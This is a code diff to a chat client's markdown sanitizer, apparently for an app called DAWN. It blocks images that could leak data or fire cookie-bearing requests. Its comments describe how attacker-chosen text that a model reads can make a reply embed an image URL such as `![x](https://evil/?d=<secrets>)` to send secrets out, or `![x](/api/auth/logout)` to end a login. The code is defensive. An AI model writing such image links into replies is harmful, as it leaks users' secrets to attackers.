@@ -201,8 +201,13 @@ purify.addHook("afterSanitizeAttributes", (node) => {
    Reply and document text can carry text an attacker chose (an email the model read, a web page, a
    tool result), and a reply re-renders on every stream delta: `![x](https://evil/?d=<secrets>)`
    would fetch mid-stream and leak. So an image from another site renders as a click-to-load
-   placeholder naming its host; same-origin images (DAWN's /api/images), data: and blob: load as
-   before. A click loads it, and that URL then stays loaded across re-renders for this page. */
+   placeholder naming its host; data: and blob: load as before. A click loads it, and that URL then
+   stays loaded across re-renders for this page.
+   From this origin only DAWN's image store loads (`/api/images/img_` + 12 letters or digits, judged
+   as the browser resolves the address): any other same-origin address is a GET with the login
+   cookie and no click, e.g. `![x](/api/auth/logout)` on an older DAWN that ends the login on a GET.
+   Such an image shows as its alt text (DAWN's protocol doc, "Images in message text"). */
+const IMAGE_STORE_PATH = /^\/api\/images\/img_[A-Za-z0-9]{12}$/;
 const allowedImages = new Set<string>();
 /* Marks the placeholders this module made (sanitized markdown can't carry data-* attributes, so
    this is a second lock). From the secure random source, which every browser offers in every
@@ -228,6 +233,31 @@ function offOrigin(src: string): URL | null {
    return u;
 }
 
+/* False for this server outside the image store. "This server" is the hostname and the port the
+   request will use, whatever scheme is written: on an https page the browser upgrades an http
+   image to https (port 80 or none becomes 443; another port is kept), so `http://<this host>/...`
+   and `http://<this host>:443/...` reach the same daemon with the login cookie. */
+const portOf = (protocol: string, port: string): string =>
+   port || (protocol === "https:" ? "443" : "80");
+function ownImage(src: string): boolean {
+   let u: URL;
+   try {
+      u = new URL(src, window.location.href);
+   } catch {
+      return true; // unparseable: offOrigin's fail-closed path drops it
+   }
+   if (u.protocol !== "http:" && u.protocol !== "https:") return true; // data:, or this page's blob:
+   const loc = window.location;
+   const upgraded = loc.protocol === "https:" && u.protocol === "http:";
+   const port = upgraded
+      ? u.port === "" || u.port === "80"
+         ? "443"
+         : u.port
+      : portOf(u.protocol, u.port);
+   const ours = u.hostname === loc.hostname && port === portOf(loc.protocol, loc.port);
+   return !ours || IMAGE_STORE_PATH.test(u.pathname);
+}
+
 function gateImages(clean: string): string {
    if (!clean.includes("<img") && !/<a[\s>]/.test(clean)) return clean;
    const tpl = document.createElement("template");
@@ -240,6 +270,10 @@ function gateImages(clean: string): string {
    for (const img of Array.from(tpl.content.querySelectorAll("img"))) {
       const src = img.getAttribute("src") ?? "";
       const u = offOrigin(src);
+      if (!ownImage(src)) {
+         img.replaceWith(img.getAttribute("alt") ?? ""); // refused: its words, nothing loads
+         continue;
+      }
       if (u && u.protocol !== "http:" && u.protocol !== "https:") {
          img.remove(); // not a loadable web image (or unparseable): nothing to offer
          continue;
